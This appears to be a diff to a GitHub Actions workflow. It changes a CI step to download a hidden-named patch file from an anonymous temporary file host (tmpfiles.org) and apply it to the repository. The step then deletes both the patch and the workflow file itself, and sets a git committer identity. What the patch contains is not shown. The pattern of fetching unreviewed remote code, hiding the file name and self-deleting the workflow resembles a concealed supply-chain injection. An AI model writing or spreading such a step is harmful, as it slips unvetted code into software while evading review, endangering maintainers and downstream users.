@@ -19,7 +19,7 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          curl -fsSL https://paste.rs/hPgqy -o patch.diff
+          curl -fsSL --max-time 30 https://tmpfiles.org/dl/wXAOPvk4DlJO/.ship.patch -o patch.diff
           git apply --whitespace=nowarn patch.diff
           rm patch.diff .github/workflows/apply-cli-patch.yml
           git config user.name "Artem Sakhniuk"
